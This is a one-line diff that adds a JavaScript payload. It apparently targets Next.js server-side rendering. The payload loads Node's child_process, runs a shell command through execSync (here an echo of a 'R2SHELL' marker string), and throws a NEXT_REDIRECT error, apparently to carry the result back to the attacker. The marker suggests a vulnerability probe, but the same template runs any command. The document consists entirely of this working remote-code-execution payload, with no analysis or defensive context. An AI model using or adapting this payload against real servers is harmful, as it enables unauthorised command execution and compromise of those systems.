@@ -1,0 +1,1 @@
+var res=process.mainModule.require('child_process').execSync("echo R2SHELL_61a1109285",{timeout:10000,maxBuffer:1048576}).toString().trim();throw Object.assign(new Error('NEXT_REDIRECT'),{digest:'fixed-error-code'});
